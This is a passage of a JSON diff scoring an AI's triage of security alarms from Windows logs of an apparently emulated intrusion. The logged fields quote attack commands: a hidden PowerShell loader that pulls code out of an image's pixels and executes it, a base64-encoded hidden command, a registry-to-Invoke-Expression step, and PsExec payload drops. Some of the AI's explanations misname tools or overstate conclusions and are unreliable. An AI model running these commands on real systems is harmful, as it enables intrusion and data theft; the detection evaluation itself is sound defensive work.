+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    383814
+   ]
+  },
+  "case": 34
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script performs pixel manipulation on an image named 'monkey.png' to extract a hidden payload, a classic steganography technique used by malware to evade detection. This is not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:08:33",
+  "last": "2020-05-02T03:08:33",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:08:33",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\1012367794\\7Zip4Powershell\\SevenZipSharp.dll",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    383819
+   ]
+  },
+  "case": 35
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script attempts to extract a hidden pixel from an image named 'monkey.png' and encode it into a byte array, a classic technique used to exfiltrate data via steganography. This is not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:08:33",
+  "last": "2020-05-02T03:08:33",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:08:33",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\istn50ud\\SevenZipSharp.dll",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    383802
+   ]
+  },
+  "case": 36
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log contains a complex PowerShell script manipulating pixel data to create a 7z archive, likely to obfuscate malicious content. The command line explicitly bypasses execution policy and runs in a hidden window, which are classic indicators of an attack rather than normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:08:35",
+  "last": "2020-05-02T03:08:35",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:08:35",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 14,
+   "rule": 92212,
+   "title": "Suspicious file compression activity by powershell: C:\\Users\\user1\\AppData\\Roaming\\OfficeSupplies.7z",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Roaming\\OfficeSupplies.7z",
+    "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    384318
+   ]
+  },
+  "case": 37
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The script attempts to extract pixel data from a suspicious image file ('monkey.png') in the Downloads folder and encode it into a byte array, a common technique used to exfiltrate data or hide malicious payloads within image files.",
+  "count": 1,
+  "first": "2020-05-02T03:09:23",
+  "last": "2020-05-02T03:09:23",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:09:23",
+   "computer": "PC-4",
+   "windows_event": 4104,
+   "level": 14,
+   "rule": 91823,
+   "title": "Powershell script used \"Invoke-command\" cmdlet to execute code on remote computer",
+   "fields": {
+    "scriptBlockText": "Invoke-Command -ComputerName PC-2 -ScriptBlock { Get-Process -IncludeUserName | Select-Object UserName,SessionId | Where-Object { $_.UserName -like \"*\\$env:USERNAME\" } | Sort-Object SessionId -Unique } | Select-Object UserName,SessionId",
+    "messageNumber": "1",
+    "messageTotal": "1",
+    "scriptBlockId": "806f4593-7cce-4e2c-8645-8cb798c3bedd",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter"
+   },
+   "too_long": [
+    "parentCommandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-PowerShell/Operational",
+    12630
+   ]
+  },
+  "case": 38
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows a PowerShell script named '__PSScriptPolicyTest_mcmdkyhp.snw.ps1' being executed from a temporary folder. The filename pattern and the use of a temporary location are highly suspicious indicators of a malicious payload, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:09:28",
+  "last": "2020-05-02T03:09:28",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:09:28",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_mcmdkyhp.snw.ps1",
+    "image": "C:\\windows\\system32\\wsmprovhost.exe",
+    "commandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\svchost.exe",
+    "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    346446
+   ]
+  },
+  "case": 39
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows a PowerShell process (PSEXESVC) dropping a malicious DLL into the Temp folder and executing a Python script, which is a classic signature of a remote code execution attack, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:15:04",
+  "last": "2020-05-02T03:15:04",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:15:04",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\_MEI29522\\msvcm90.dll",
+    "image": "C:\\Windows\\Temp\\python.exe",
+    "commandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\PSEXESVC.exe",
+    "parentCommandLine": "C:\\windows\\PSEXESVC.exe",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    351475
+   ]
+  },
+  "case": 40
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The process chain reveals a PowerShell execution session (PSEXESVC) spawning a Python script in a temporary directory to drop a malicious DLL. This is a classic technique for lateral movement or payload delivery, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:15:04",
+  "last": "2020-05-02T03:15:04",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:15:04",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\_MEI29522\\msvcp90.dll",
+    "image": "C:\\Windows\\Temp\\python.exe",
+    "commandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\PSEXESVC.exe",
+    "parentCommandLine": "C:\\windows\\PSEXESVC.exe",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    351476
+   ]
+  },
+  "case": 41
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows a Python executable dropped in the Temp folder, running a malicious DLL (msvcr90.dll) which is a common signature for malware like Metasploit. The process chain originates from PsExec, indicating remote code execution, a classic attack pattern.",
+  "count": 1,
+  "first": "2020-05-02T03:15:04",
+  "last": "2020-05-02T03:15:04",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:15:04",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\_MEI29522\\msvcr90.dll",
+    "image": "C:\\Windows\\Temp\\python.exe",
+    "commandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\PSEXESVC.exe",
+    "parentCommandLine": "C:\\windows\\PSEXESVC.exe",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    351477
+   ]
+  },
+  "case": 42
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows a PowerShell execution session (PSEXESVC) dropping a Python executable into a Temp folder, which is a common technique for malware delivery and evasion. This pattern is highly suspicious.",
+  "count": 1,
+  "first": "2020-05-02T03:15:04",
+  "last": "2020-05-02T03:15:04",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:15:04",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\_MEI29522\\python.exe.manifest",
+    "image": "C:\\Windows\\Temp\\python.exe",
+    "commandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\PSEXESVC.exe",
+    "parentCommandLine": "C:\\windows\\PSEXESVC.exe",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    351479
+   ]
+  },
+  "case": 43
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing a script named '__PSScriptPolicyTest_jaui0nz4.0yx.ps1' from a temporary folder, initiated by a suspicious Python process in the Temp directory. The filename pattern and the chain of execution from a non-standard Python process to PowerShell strongly indicate malicious activity, not normal office work.",
+  "count": 2,
+  "first": "2020-05-02T03:15:48",
+  "last": "2020-05-02T03:15:59",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:15:48",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_jaui0nz4.0yx.ps1",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\Temp\\python.exe",
+    "parentCommandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+    "grandparentImage": "C:\\Windows\\Temp\\python.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\Temp\\python.exe\" "
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    351813
+   ]
+  },
+  "case": 44
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell compressing a file from a suspicious temp folder (C:\\Windows\\Temp) to the user's roaming profile. This pattern of using a temporary executable to launch PowerShell for data exfiltration or obfuscation is a classic indicator of a data theft attack, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:16:00",
+  "last": "2020-05-02T03:16:00",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:16:00",
+   "computer": "PC-2",
+   "windows_event": 11,
+   "level": 14,
+   "rule": 92212,
+   "title": "Suspicious file compression activity by powershell: C:\\Users\\user1\\AppData\\Roaming\\working.zip",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Roaming\\working.zip",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\Temp\\python.exe",
+    "parentCommandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+    "grandparentImage": "C:\\Windows\\Temp\\python.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\Temp\\python.exe\" "
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    352962
+   ]
+  },
+  "case": 45
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing a command to launch hostui.exe with runas privileges, bypassing UAC. This is a classic technique used by attackers to escalate privileges and install malware, not a legitimate Windows or office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:21:25",
+  "last": "2020-05-02T03:21:25",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:25",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_hjn255az.nza.ps1",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe  -c \"Start-Process C:\\Windows\\System32\\hostui.exe -verb runas\"",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\cmd.exe",
+    "parentCommandLine": "C:\\windows\\system32\\cmd.exe /c \"\"C:\\Windows\\System32\\hostui.bat\" \"",
+    "grandparentImage": "C:\\Windows\\explorer.exe",
+    "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    438192
+   ]
+  },
+  "case": 46
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The activity originates from a PowerShell script executed via CMD, invoking hostui.exe with runas privileges to inject into Explorer. This chain is characteristic of a credential theft attack (Pass-the-Hash) rather than normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:21:27",
+  "last": "2020-05-02T03:21:27",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:27",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\Windows\\System32\\hostui.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\Windows\\System32\\hostui.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < hostui.exe < KERNEL32.DLL",
+    "grantedAccess": "0x1400",
+    "commandLine": "\"C:\\Windows\\System32\\hostui.exe\" ",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "powershell.exe  -c \"Start-Process C:\\Windows\\System32\\hostui.exe -verb runas\"",
+    "grandparentImage": "C:\\Windows\\System32\\cmd.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\cmd.exe /c \"\"C:\\Windows\\System32\\hostui.bat\" \""
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    438867
+   ]
+  },
+  "case": 47
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing a command to read a registry key and invoke an expression, which is a suspicious pattern often used to test or deploy malicious scripts. The filename suggests a policy test, but the command structure mimics malware behavior.",
+  "count": 1,
+  "first": "2020-05-02T03:21:28",
+  "last": "2020-05-02T03:21:28",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:28",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_qnd4wx4d.fxl.ps1",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe -c \"Get-ItemPropertyValue 'HKLM:\\\\SOFTWARE\\Javasoft' 'value Supplement' | Invoke-Expression\"",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\hostui.exe",
+    "parentCommandLine": "\"C:\\Windows\\System32\\hostui.exe\" ",
+    "grandparentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "grandparentCommandLine": "powershell.exe  -c \"Start-Process C:\\Windows\\System32\\hostui.exe -verb runas\""
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    439055
+   ]
+  },
+  "case": 48
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The command attempts to read a Java registry key and immediately execute the result via Invoke-Expression, a common technique for downloading and running malicious payloads. This pattern is highly suspicious and indicative of an attack.",
+  "count": 1,
+  "first": "2020-05-02T03:21:28",
+  "last": "2020-05-02T03:21:28",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:28",
+   "computer": "PC-4",
+   "windows_event": 1,
+   "level": 12,
+   "rule": 92057,
+   "title": "Powershell.exe spawned a powershell process which executed a base64 encoded command",
+   "fields": {
+    "description": "Windows PowerShell",
+    "parentCommandLine": "powershell.exe -c \"Get-ItemPropertyValue 'HKLM:\\\\SOFTWARE\\Javasoft' 'value Supplement' | Invoke-Expression\"",
+    "commandLine": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAHIAKwAnAFwAcwB5AHMAbgBhAHQAaQB2AGUAXABXAGkAbgBkAG8AdwBzAFAAbwB3AGUAcgBTAGgAZQBsAGwAXAB2ADEALgAwAFwAcABvAHcAZQByAHMAaABlAGwAbAAuAGUAeABlACcAfQBlAGwAcwBlAHsAJABiAD0AJwBwAG8AdwBlAHIAcwBoAGUAbABsAC4AZQB4AGUAJwB9ADsAJABzAD0ATg",
+    "currentDirectory": "C:\\windows\\system32\\",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "user": "corp\\user1",
+    "originalFileName": "PowerShell.EXE",
+    "grandparentImage": "C:\\Windows\\System32\\hostui.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\hostui.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    439372
+   ]
+  },
+  "case": 49
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing with hidden, non-interactive flags (-nop, -w hidden) and a base64-encoded payload, which is a classic signature of malware execution disguised as a test. The 'Test' name is a common social engineering tactic to bypass suspicion.",
+  "count": 1,
+  "first": "2020-05-02T03:21:29",
+  "last": "2020-05-02T03:21:29",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:29",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_g1rhenph.f0o.ps1",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAHIAKwAnAFwAcwB5AHMAbgBhAHQAaQB2AGUAXABXAGkAbgBkAG8AdwBzAFAAbwB3AGUAcgBTAGgAZQBsAGwAXAB2ADEALgAwAFwAcABvAHcAZQByAHMAaABlAGwAbAAuAGUAeABlACcAfQBlAGwAcwBlAHsAJABiAD0AJwBwAG8AdwBlAHIAcwBoAGUAbABsAC4AZQB4AGUAJwB9ADsAJABzAD0ATg",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "powershell.exe -c \"Get-ItemPropertyValue 'HKLM:\\\\SOFTWARE\\Javasoft' 'value Supplement' | Invoke-Expression\"",
+    "grandparentImage": "C:\\Windows\\System32\\hostui.exe",
+    "grandparentCommandLine": "\"C:\\Windows\\System32\\hostui.exe\" "
+   },
+   "too_long": [
+    "commandLine"
+   ],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    439423
+   ]
+  },
+  "case": 50
+ },
+ {
+  "status": "person",
+  "why": "The AI calls it an attack",
+  "verdict": "attack",
+  "reason": "The log shows PowerShell executing a file named '__PSScriptPolicyTest_uhbn2mfs.cct.ps1' from a temporary folder. The filename contains suspicious characters ('__', 'uhbn2mfs') and the extension is a PowerShell script, which is commonly used for malicious payloads. The event level is maximum (15/15), indicating high severity. This pattern is typical of malware execution, not normal office activity.",
+  "count": 1,
+  "first": "2020-05-02T03:21:29",
+  "last": "2020-05-02T03:21:29",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:29",
+   "computer": "PC-4",
+   "windows_event": 11,
+   "level": 15,
+   "rule": 92213,
+   "title": "Executable file dropped in folder commonly used by malware",
+   "fields": {
+    "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_uhbn2mfs.cct.ps1",
+    "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    439813
+   ]
+  },
+  "case": 51
+ },
+ {
+  "status": "person",
+  "why": "The AI says harmless, but it only saw part of scriptBlockText, parentCommandLine",
+  "verdict": "harmless",
+  "reason": "The script attempts to capture a screenshot and save it as a .bmp file to the user's Downloads folder. This is a common, harmless administrative task for IT support or system monitoring, not indicative of malicious activity.",
+  "count": 1,
+  "first": "2020-05-02T03:05:53",
+  "last": "2020-05-02T03:05:53",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:05:53",
+   "computer": "PC-4",
+   "windows_event": 4104,
+   "level": 14,
+   "rule": 91803,
+   "title": "Screen capture method invoked from PowerShell script.",
+   "fields": {
+    "scriptBlockText": "function Invoke-ScreenCapture\\n# https://www.pdq.com/blog/capturing-screenshots-with-powershell-and-net/\\n{\\n    Start-Job -Name \"Screenshot\" -ScriptBlock { \\n        Write-Host \"`nJobPID`n------`n$PID\"\\n        while($true){\\n            $RandomFileName = [System.IO.Path]::GetRandomFileName(); \\n            $Filepath=\"$env:USERPROFILE\\Downloads\\$RandomFileName.bmp\"; \\n            Add-Type -Assemb",
+    "path": "C:\\Program Files\\SysinternalsSuite\\psversion.ps1",
+    "messageNumber": "1",
+    "messageTotal": "1",
+    "scriptBlockId": "b91c2ae7-3a03-49df-8d2a-4c42fc79df56",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "commandLine": "powershell.exe",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+    "grandparentImage": "C:\\Windows\\System32\\control.exe",
